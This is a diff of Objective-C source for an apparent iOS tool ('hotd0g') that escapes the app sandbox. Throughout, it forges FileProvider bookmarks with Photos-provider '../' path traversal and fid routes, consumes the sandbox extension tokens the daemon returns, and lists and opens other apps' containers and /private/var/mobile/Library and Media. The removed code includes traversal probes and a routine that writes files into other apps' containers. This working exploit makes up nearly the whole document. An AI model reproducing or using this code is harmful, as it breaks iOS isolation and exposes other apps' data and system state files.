+        // instead of failing the same way until the app is restarted.
+        NSRecursiveLock *lock = wq_hd_lock();
+        [lock lock];
+        [gHDKnownInodes removeObjectForKey:canonical];
+        [lock unlock];
+        return -5;
+    }
+    return handle;
 }
 
-static NSArray<NSDictionary *> *ErrorChain(NSError *error) {
-    NSMutableArray<NSDictionary *> *chain = [NSMutableArray array];
-    NSError *current = error;
-    for (NSUInteger depth = 0; current && depth < 8; depth++) {
-        NSMutableDictionary *info = [NSMutableDictionary dictionary];
-        for (id key in current.userInfo) {
-            id value = current.userInfo[key];
-            info[[key description]] = [key isEqual:NSUnderlyingErrorKey]
-                ? ErrorValueDescription(value) : ErrorValueDescription(value);
-        }
-        [chain addObject:@{
-            @"domain": current.domain,
-            @"code": @(current.code),
-            @"userInfo": info,
-        }];
-        current = current.userInfo[NSUnderlyingErrorKey];
-        if (![current isKindOfClass:NSError.class]) break;
+// The daemon can resolve a plain bookmark of a path it can reach even when we
+// cannot make a FileProvider identifier for it. On iOS 15-17 this needs no
+// carrier at all; from iOS 18 it is refused for the container paths.
+static int64_t wq_hd_try_plain(NSString *canonical, NSString **outError)
+{
+    NSData *bm = nil;
+    NSError *e = nil;
+    if (!wq_hd_bookmark_for(canonical, &bm, &e) || !bm.length) {
+        if (outError) *outError = [NSString stringWithFormat:@"bookmark failed (%@ %ld)", e.domain, (long)e.code];
+        return -4;
     }
-    return chain;
+    NSData *scope = nil;
+    NSString *path = nil;
+    if (!wq_hd_resolve_bookmark(bm, &path, &scope, 8.0, outError)) return -4;
+    int64_t handle = wq_hd_consume_scope(scope);
+    if (handle < 0) {
+        if (outError) *outError = @"token could not be consumed";
+        return -5;
+    }
+    if (!wq_hd_openable(canonical)) {
+        if (outError) *outError = @"plain bookmark token didn't open the path";
+        wq_hd_release(handle);
+        return -5;
+    }
+    return handle;
 }
 
-static NSArray<NSString *> *BookmarkKeySummary(NSData *bm) {
-    NSDictionary<NSNumber *, NSArray *> *keys = BMAllKeys(bm);
-    NSMutableArray<NSString *> *out = [NSMutableArray array];
-    for (NSNumber *key in [keys.allKeys sortedArrayUsingSelector:@selector(compare:)]) {
-        NSArray *record = keys[key];
-        [out addObject:[NSString stringWithFormat:@"0x%04x/0x%04x/%lu",
-            key.unsignedIntValue, [record[0] unsignedIntValue],
-            (unsigned long)[record[1] length]]];
-    }
-    return out;
+NSString *wq_hotdog_identity_problem(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    NSString *problem = gHDIdentityProblem;
+    [lock unlock];
+    return problem;
 }
 
-static NSDictionary *ReplyShapeResolveWithReplyTimeout(NSData *bm, NSString *label, NSData **outReply,
-                                                        NSTimeInterval timeout, BOOL releaseScopes) {
-    if (!bm.length) return @{ @"label": label, @"state": @"no-bookmark" };
-    __block id wrapper = nil;
-    __block NSData *reply = nil;
-    __block NSError *replyError = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
-        wrapper = w;
-        reply = b;
-        replyError = e;
-        dispatch_semaphore_signal(sem);
-    }];
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
-            (int64_t)(timeout * NSEC_PER_SEC))) != 0)
-        return @{ @"label": label, @"state": @"timeout" };
-
-    NSData *scope = nil, *promiseScope = nil, *originalScope = nil;
-    NSString *url = nil, *promiseURL = nil, *originalURL = nil;
-    id originalWrapper = nil;
-    @try {
-        scope = [wrapper valueForKey:@"scope"];
-        url = [[wrapper valueForKey:@"url"] path];
-        promiseScope = [wrapper valueForKey:@"promiseScope"];
-        promiseURL = [[wrapper valueForKey:@"promiseURL"] path];
-        originalWrapper = [wrapper valueForKey:@"originalDocumentURLWrapper"];
-        originalScope = [originalWrapper valueForKey:@"scope"];
-        originalURL = [[originalWrapper valueForKey:@"url"] path];
-    } @catch (NSException *ex) {
-        return @{ @"label": label, @"state": @"kvc-error", @"error": ex.reason };
-    }
-
-    NSData *replyFPIDData = BMRecordFor(reply, 0x2070, NULL);
-    NSString *replyFPID = replyFPIDData.length
-        ? [[NSString alloc] initWithData:replyFPIDData encoding:NSUTF8StringEncoding] : nil;
-    NSData *inputFPIDData = BMRecordFor(bm, 0x2070, NULL);
-    NSString *inputFPID = inputFPIDData.length
-        ? [[NSString alloc] initWithData:inputFPIDData encoding:NSUTF8StringEncoding] : nil;
-    char magic[5] = {0};
-    if (reply.length >= 4) [reply getBytes:magic range:NSMakeRange(0, 4)];
-
-    NSMutableDictionary *row = [NSMutableDictionary dictionaryWithDictionary:@{
-        @"label": label,
-        @"state": wrapper ? @"wrapper" : @"refused",
-        @"error": replyError.localizedDescription ?: @"",
-        @"errorChain": ErrorChain(replyError),
-        @"wrapperClass": wrapper ? NSStringFromClass([wrapper class]) : @"",
-        @"url": NormalizedPrivatePath(url),
-        @"tokenClass": TokenClass(scope),
-        @"tokenBytes": @(scope.length),
-        @"tokenPreview": TokenPreview(scope),
-        @"promiseURL": NormalizedPrivatePath(promiseURL),
-        @"promiseBytes": @(promiseScope.length),
-        @"originalURL": NormalizedPrivatePath(originalURL),
-        @"originalBytes": @(originalScope.length),
-        @"inputBytes": @(bm.length),
-        @"inputFPID": inputFPID ?: @"",
-        @"inputKeys": BookmarkKeySummary(bm),
-        @"replyBytes": @(reply.length),
-        @"replyPresent": @(reply != nil),
-        @"replyEqualsInput": @([reply isEqualToData:bm]),
-        @"replyMagic": reply.length >= 4 ? @(magic) : @"",
-        @"replyFPID": replyFPID ?: @"",
-        @"replyRootFlagBytes": @(BMRecordFor(reply, 0x2030, NULL).length),
-        @"replyNestedVolumeBytes": @(BMRecordFor(reply, 0x2040, NULL).length),
-        @"replyKeys": BookmarkKeySummary(reply),
-    }];
-    if (outReply) *outReply = reply;
-    int releaseErrors = 0;
-    if (scope.length) {
-        int64_t handle = ConsumeScope(scope);
-        row[@"handle"] = @(handle);
-        if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
-    }
-    if (promiseScope.length) {
-        int64_t handle = ConsumeScope(promiseScope);
-        if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
-    }
-    if (originalScope.length) {
-        int64_t handle = ConsumeScope(originalScope);
-        if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
-    }
-    if (releaseScopes) row[@"releaseErrorCount"] = @(releaseErrors);
-    return row;
+BOOL wq_hotdog_service_refused(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    BOOL refused = gHDServiceRefused;
+    [lock unlock];
+    return refused;
 }
 
-static NSDictionary *ReplyShapeResolveWithReply(NSData *bm, NSString *label, NSData **outReply) {
-    return ReplyShapeResolveWithReplyTimeout(bm, label, outReply, 5, NO);
-}
-
-static NSDictionary *ReplyShapeResolve(NSData *bm, NSString *label) {
-    return ReplyShapeResolveWithReply(bm, label, NULL);
-}
-
-#pragma mark - relative path traversal probes
-
-static NSDictionary *TraversalResolve(NSData *carrier, NSString *blob, NSString *item, NSString *expectedPath) {
-    NSString *fpid = FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider", @"", item);
-    NSString *err = nil;
-    NSData *forged = RebuildWithKey(carrier, 0x2070,
-        [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101, NO, &err);
-    int beforeFD = expectedPath.length ? open(expectedPath.fileSystemRepresentation, O_RDONLY) : -1;
-    int beforeError = beforeFD < 0 ? errno : 0;
-    if (beforeFD >= 0) close(beforeFD);
-    NSMutableDictionary *row = [ReplyShapeResolve(forged, item) mutableCopy];
-    NSString *standardized = NormalizedPrivatePath([row[@"url"] stringByStandardizingPath]);
-    BOOL urlMatches = expectedPath.length && [standardized isEqualToString:expectedPath];
-    NSString *target = expectedPath.length ? expectedPath : row[@"url"];
-    int afterFD = target.length ? open(target.fileSystemRepresentation, O_RDONLY) : -1;
-    int afterError = afterFD < 0 ? errno : 0;
-    unsigned long long afterIno = 0;
-    if (afterFD >= 0) {
-        struct stat st;
-        if (fstat(afterFD, &st) == 0) afterIno = st.st_ino;
-        close(afterFD);
+WQHotdogServiceState wq_hotdog_probe_service(NSTimeInterval *seconds, NSString **detail)
+{
+    if (seconds) *seconds = 0;
+    if (detail) *detail = nil;
+    wq_hd_load_frameworks();
+    NSData *selfBM = nil;
+    if (!wq_hd_bookmark_for(NSTemporaryDirectory() ?: NSHomeDirectory(), &selfBM, NULL) || !selfBM.length) {
+        if (detail) *detail = @"could not bookmark the app's own folder";
+        return WQHotdogServiceUnknown;
     }
-    row[@"expectedPath"] = expectedPath ?: @"";
-    row[@"standardizedResolvedPath"] = standardized ?: @"";
-    row[@"urlMatches"] = @(urlMatches);
-    row[@"beforeOpenError"] = @(beforeError);
-    row[@"afterOpenError"] = @(afterError);
-    row[@"afterInode"] = @(afterIno);
-    row[@"newOpenAccess"] = @(expectedPath.length && urlMatches && beforeFD < 0 && afterFD >= 0);
-    row[@"bytesRead"] = @0;
-    return row;
+    CFAbsoluteTime start = CFAbsoluteTimeGetCurrent();
+    id connection = nil;
+    NSString *error = nil;
+    NSInteger code = 0;
+    // A connection of its own, closed again: the one grants use is untouched.
+    BOOL ok = wq_hd_probe_connection(NO, selfBM, &connection, NULL, &error, &code);
+    // Not after a timeout: a second three-second wait says nothing new.
+    if (!ok && code != -1001) ok = wq_hd_probe_connection(YES, selfBM, &connection, NULL, &error, &code);
+    if (seconds) *seconds = CFAbsoluteTimeGetCurrent() - start;
+    if (ok) {
+        [(id<WQHDXPCConnection>)connection invalidate];
+        return WQHotdogServiceAnswering;
+    }
+    if (detail) *detail = error;
+    if (code == -1001) return WQHotdogServiceNotAnswering;
+    if ([error hasPrefix:@"NSCocoaErrorDomain"] && (code == 4097 || code == 4099)) return WQHotdogServiceNotRunning;
+    if ([error hasPrefix:@"NSPOSIXErrorDomain"] && code == EPERM) return WQHotdogServiceRefusing;
+    return WQHotdogServiceUnknown;
 }
 
-NSDictionary *hd_photos_grant(NSString *path) {
-    NSString *mediaRoot = @"/private/var/mobile/Media";
-    NSString *containersRoot = @"/private/var/mobile/Containers";
-    NSString *libraryRoot = @"/private/var/mobile/Library";
-    NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
-    if (!gProxy) hd_connect();
-    NSData *carrier = nil;
-    NSString *blob = nil, *domain = nil;
-    NSString *carrierError = nil;
-    if (!FPCarrier(&carrier, &blob, &domain, &carrierError))
-        return @{ @"ok": @NO, @"stage": @"carrier", @"error": carrierError ?: @"no carrier" };
+BOOL wq_hotdog_plain_bookmark_available(void)
+{
+    return WQHotdogPlainBookmarkAvailableForVersion(NSProcessInfo.processInfo.operatingSystemVersion.majorVersion);
+}
 
-    // Containers is reached by climbing one level less than Media.
-    NSString *item = nil;
-    if ([canonical isEqualToString:mediaRoot] || [canonical hasPrefix:[mediaRoot stringByAppendingString:@"/"]]) {
-        item = @"../../../../../Media";
-        if (canonical.length > mediaRoot.length)
-            item = [item stringByAppendingString:[canonical substringFromIndex:mediaRoot.length]];
-    } else if ([canonical isEqualToString:libraryRoot] || [canonical hasPrefix:[libraryRoot stringByAppendingString:@"/"]]) {
-        // Library includes Mobile Documents and the Wallet/SpringBoard state
-        // files Facet edits. Blobswap uses the same five-level climb here.
-        item = @"../../../../../Library";
-        if (canonical.length > libraryRoot.length)
-            item = [item stringByAppendingString:[canonical substringFromIndex:libraryRoot.length]];
-    } else if ([canonical hasPrefix:[containersRoot stringByAppendingString:@"/"]]) {
-        item = [@"../../../../" stringByAppendingString:[canonical substringFromIndex:containersRoot.length + 1]];
+BOOL wq_hotdog_available(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    BOOL connected = gHDConnected;
+    [lock unlock];
+    if (connected) return YES;
+    NSString *error = nil;
+    BOOL ok = wq_hd_connect(&error);
+    return ok;
+}
+
+int64_t wq_hotdog_token(NSString *path)
+{
+    NSString *canonical = wq_hd_norm(path);
+    if (!wq_hotdog_supports(canonical)) return -1;
+    if (wq_hd_path_recently_failed(canonical)) return -4;
+
+    int64_t handle = -1;
+    NSString *photosError = nil, *fidError = nil, *plainError = nil;
+    if (!wq_hd_connect(NULL)) {
+        wq_hd_note_failure(canonical);
+        return -2;
+    }
+    // The forged routes (Photos "../", LocalStorage fid=) need a carrier. The
+    // plain bookmark doesn't: on iOS 15/16/17 the daemon resolves it with no
+    // carrier at all, so it is always tried. Without a carrier, skip the
+    // forged routes instead of failing each one per folder (a device log on
+    // iOS 27.0.1 showed 1,154 such failures with Prefer hotd0g).
+    BOOL carrier = wq_hd_carrier(NULL, NULL);
+    if (carrier) {
+        handle = wq_hd_try_photos(canonical, &photosError);
+        if (handle < 0) handle = wq_hd_try_fid(canonical, &fidError);
     } else {
-        return @{ @"ok": @NO, @"error": @"path must be under /private/var/mobile/Media, /private/var/mobile/Library or /private/var/mobile/Containers" };
+        photosError = fidError = @"no carrier";
+    }
+    if (handle < 0) handle = wq_hd_try_plain(canonical, &plainError);
+    // iOS 27.2 refuses the grant for some folders in Library (Caches,
+    // Preferences) while the grant for Library itself still covers them: on
+    // 27.2.1 both list, and their files open for writing except a few iOS
+    // blocks one by one (com.apple.springboard.plist). The caller checks the
+    // handle really opens the target (wq_grant_opens), so a Library grant that
+    // doesn't reach it is released again.
+    if (handle < 0 && carrier && wq_hd_under(canonical, kLibraryRoot) && ![canonical isEqualToString:kLibraryRoot]) {
+        NSString *libraryError = nil;
+        handle = wq_hd_try_photos(kLibraryRoot, &libraryError);
+        if (handle < 0) handle = wq_hd_try_fid(kLibraryRoot, &libraryError);
+        static dispatch_once_t announced;
+        if (handle >= 0) dispatch_once(&announced, ^{
+            wq_log(@"hotdog: %@ refused its own grant; using the grant for Library instead", canonical);
+        });
     }
 
-    NSMutableDictionary *result = [TraversalResolve(carrier, blob, item, canonical) mutableCopy];
-    result[@"ok"] = @([result[@"state"] isEqualToString:@"wrapper"] &&
-                      [result[@"urlMatches"] boolValue] && [result[@"afterOpenError"] intValue] == 0);
-    return result;
+    if (handle >= 0) {
+        wq_hd_set_status([NSString stringWithFormat:@"active (%@)", canonical.lastPathComponent ?: canonical]);
+        // A resolved-path mismatch is not fatal (the token can cover the
+        // parent); the openable check above is what decides.
+        // One line per folder buried the rest of the Log (1,430 of 1,462
+        // lines on an iPad listing): log the first grant, then a count.
+        static NSUInteger granted;
+        NSRecursiveLock *lock = wq_hd_lock();
+        [lock lock];
+        NSUInteger count = ++granted;
+        [lock unlock];
+        NSString *route = carrier ? @"" : @" (plain bookmark, no carrier)";
+        if (count == 1) wq_log(@"hotdog: granted %@%@", canonical, route);
+        else if (count % 500 == 0) wq_log(@"hotdog: %lu folders granted (latest %@%@)", (unsigned long)count, canonical, route);
+        return handle;
+    }
+    wq_hd_note_failure(canonical);
+    NSString *detail = [NSString stringWithFormat:@"grant failed for %@ (photos=%@, fid=%@, plain=%@)",
+                        canonical, photosError ?: @"skip", fidError ?: @"skip", plainError ?: @"skip"];
+    if (!carrier) {
+        // The same failure for every folder: log the first and then a count.
+        static NSUInteger failedWithoutCarrier;
+        NSRecursiveLock *lock = wq_hd_lock();
+        [lock lock];
+        NSUInteger count = ++failedWithoutCarrier;
+        [lock unlock];
+        wq_hd_set_status(@"没有可用的 FileProvider 载体，且当前 iOS 版本拒绝普通书签路径；请在“文件”App 的“我的 iPhone”里选择一个文件夹（hotd0g Local Setup）");
+        if (count == 1) wq_log(@"hotdog: %@", detail);
+        else if (count % 500 == 0) wq_log(@"hotdog: %lu grants failed without a carrier (latest %@)", (unsigned long)count, canonical);
+        return -4;
+    }
+    wq_hd_set_status(detail);
+    wq_log(@"hotdog: %@", detail);
+    return handle < 0 ? handle : -4;
 }
 
+NSArray<NSString *> *wq_hotdog_list_dir(NSString *path)
+{
+    NSString *canonical = wq_hd_norm(path);
+    if (!wq_hotdog_supports(canonical)) return nil;
+    int64_t handle = -1;
+    DIR *dir = opendir(canonical.fileSystemRepresentation);
+    if (!dir) {
+        handle = wq_hotdog_token(canonical);
+        if (handle < 0) return nil;
+        dir = opendir(canonical.fileSystemRepresentation);
+        if (!dir) { wq_hd_release(handle); return nil; }
+    }
+    NSUInteger skipped = 0;
+    int readError = 0;
+    NSArray<NSString *> *names = wq_hd_read_names(dir, &skipped, &readError);
+    closedir(dir);
+    if (handle >= 0) wq_hd_release(handle);
+    if (skipped) wq_log(@"hotdog: %lu name(s) in %@ aren't valid UTF-8 and are not listed", (unsigned long)skipped, canonical);
+    if (readError) {
+        // A partial listing would look complete: report it as failed.
+        wq_log(@"hotdog: listing %@ stopped: %s", canonical, strerror(readError));
+        return nil;
+    }
+    return wq_hd_child_paths(canonical, names);
+}
 
-#pragma mark - external token bridge
+#else   // macOS / simulator: the regression fixtures only exercise the blob code.
+
+static id wq_hd_take_connection(void) { return nil; }
+static void wq_hd_close_connection(id connection) { (void)connection; }
+
+BOOL wq_hotdog_entitled(void) { return NO; }
+
+BOOL wq_hotdog_plain_bookmark_available(void)
+{
+    return WQHotdogPlainBookmarkAvailableForVersion(NSProcessInfo.processInfo.operatingSystemVersion.majorVersion);
+}
+
+BOOL wq_hotdog_available(void) { return NO; }
+BOOL wq_hotdog_service_refused(void) { return gHDServiceRefused; }
+NSString *wq_hotdog_identity_problem(void) { return gHDIdentityProblem; }
+WQHotdogServiceState wq_hotdog_probe_service(NSTimeInterval *seconds, NSString **detail)
+{
+    if (seconds) *seconds = 0;
+    if (detail) *detail = @"not on a device";
+    return WQHotdogServiceUnknown;
+}
+
+int64_t wq_hotdog_token(NSString *path) { (void)path; return -2; }
+
+NSArray<NSString *> *wq_hotdog_list_dir(NSString *path) { (void)path; return nil; }
+
+#endif
+
+
+#pragma mark - HDManager compatibility API
+
+void hd_set_logger(void (^log)(NSString *line)) { (void)log; }
+
+static NSDictionary *HDResultForPath(NSString *path)
+{
+    int64_t handle = wq_hotdog_token(path);
+    if (handle >= 0) return @{ @"ok": @YES, @"handle": @(handle), @"resolvedPath": wq_hd_norm(path) };
+    return @{ @"ok": @NO, @"stage": (handle == -2 ? @"connect" : @"grant"),
+              @"error": wq_hotdog_status() ?: @"hotd0g grant failed", @"code": @(handle) };
+}
+
+NSDictionary *hd_grant(NSString *path) { return HDResultForPath(path); }
+NSDictionary *hd_photos_grant(NSString *path) { return HDResultForPath(path); }
 
 NSString *hd_issue_token(NSString *path, NSString *extensionClass) {
     if (!path.length) return nil;
-    const char *cls = extensionClass.length
-        ? extensionClass.UTF8String
-        : "com.apple.app-sandbox.read-write";
+    const char *cls = extensionClass.length ? extensionClass.UTF8String : "com.apple.app-sandbox.read-write";
     char *issued = sandbox_extension_issue_file(cls, path.fileSystemRepresentation, 0);
-    if (!issued) {
-        L(@"issue_token: failed class=%@ path=%@ errno=%d", @(cls), path, errno);
-        return nil;
-    }
+    if (!issued) return nil;
     NSString *token = [NSString stringWithUTF8String:issued];
     free(issued);
-    L(@"issue_token: ok class=%@ path=%@ bytes=%lu", @(cls), path,
-      (unsigned long)token.length);
     return token;
 }
 
 int64_t hd_consume_token(NSString *token) {
     if (!token.length) return -1;
-    const char *utf8 = token.UTF8String;
-    int64_t handle = sandbox_extension_consume(utf8);
-    if (handle < 0) {
-        L(@"consume_token: failed errno=%d", errno);
-        return handle;
-    }
-    L(@"consume_token: ok handle=%lld", handle);
-    return handle;
+    return sandbox_extension_consume(token.UTF8String);
 }
 
 void hd_release_token(int64_t handle) {
     if (handle >= 0) sandbox_extension_release(handle);
 }
-
-
-// Writes a tiny marker under up to three reachable app containers, reads it back,
-// deletes it, and verifies the path is gone. Only touches tmp/Library/Caches.
-NSDictionary *hd_write_probe(void) {
-    if (!gProxy) {
-        NSDictionary *c = hd_connect();
-        if (![c[@"ok"] boolValue])
-            return @{ @"ok": @NO, @"stage": @"connect", @"error": c[@"error"] ?: @"connect failed" };
-    }
-    NSString *root = @"/private/var/mobile/Containers/Data/Application";
-    NSDictionary *g = hd_photos_grant(root);
-    if (![g[@"ok"] boolValue])
-        return @{ @"ok": @NO, @"stage": @"grant", @"error": g[@"error"] ?: @"grant failed", @"grant": g };
-
-    L(@"write probe root=%@ token=%@", root, g[@"tokenClass"] ?: @"none");
-
-    NSFileManager *fm = NSFileManager.defaultManager;
-    NSError *listErr = nil;
-    NSArray<NSString *> *names = [fm contentsOfDirectoryAtPath:root error:&listErr];
-    if (!names.count)
-        return @{ @"ok": @NO, @"stage": @"list", @"error": listErr.localizedDescription ?: @"empty" };
-
-    NSMutableArray *samples = [NSMutableArray array];
-    NSUInteger attempted = 0, written = 0, readBack = 0, removed = 0;
-    NSData *payload = [@"hotd0g-write-probe" dataUsingEncoding:NSUTF8StringEncoding];
-
-    for (NSString *name in names) {
-        if (attempted >= 3) break;
-        if (![name containsString:@"-"]) continue;
-        NSString *app = [root stringByAppendingPathComponent:name];
-        BOOL isDir = NO;
-        if (![fm fileExistsAtPath:app isDirectory:&isDir] || !isDir) continue;
-
-        NSString *target = nil;
-        for (NSString *sub in @[@"tmp", @"Library/Caches"]) {
-            NSString *candidate = [app stringByAppendingPathComponent:sub];
-            BOOL d = NO;
-            if ([fm fileExistsAtPath:candidate isDirectory:&d] && d) { target = candidate; break; }
-        }
-        if (!target) continue;
-
-        attempted++;
-        NSString *probe = [target stringByAppendingPathComponent:
-            [NSString stringWithFormat:@".hd-probe-%@", NSUUID.UUID.UUIDString]];
-        NSError *werr = nil;
-        BOOL w = [payload writeToFile:probe options:NSDataWritingAtomic error:&werr];
-        if (!w) {
-            [samples addObject:@{ @"app": name, @"dir": target, @"write": @NO,
-                                  @"errno": @(werr.code) }];
-            L(@"  write %@: FAILED errno=%ld", name, (long)werr.code);
-            continue;
-        }
-        written++;
-        NSData *back = [NSData dataWithContentsOfFile:probe];
-        BOOL same = [back isEqualToData:payload];
-        if (same) readBack++;
-        NSError *rerr = nil;
-        BOOL r = [fm removeItemAtPath:probe error:&rerr];
-        BOOL gone = ![fm fileExistsAtPath:probe];
-        if (r && gone) removed++;
-        [samples addObject:@{ @"app": name, @"dir": target, @"write": @YES,
-                              @"readback": @(same), @"removed": @(r && gone) }];
-        L(@"  write %@: write=1 readback=%d removed=%d", name, same, r && gone);
-    }
-
-    BOOL ok = attempted > 0 && written == attempted && readBack == attempted && removed == attempted;
-    L(@"write probe: attempted=%lu written=%lu readback=%lu removed=%lu -> %@",
-      (unsigned long)attempted, (unsigned long)written, (unsigned long)readBack,
-      (unsigned long)removed, ok ? @"PASS" : @"FAIL");
-    return @{ @"ok": @(ok), @"attempted": @(attempted), @"written": @(written),
-              @"readback": @(readBack), @"removed": @(removed), @"samples": samples };
-}
-
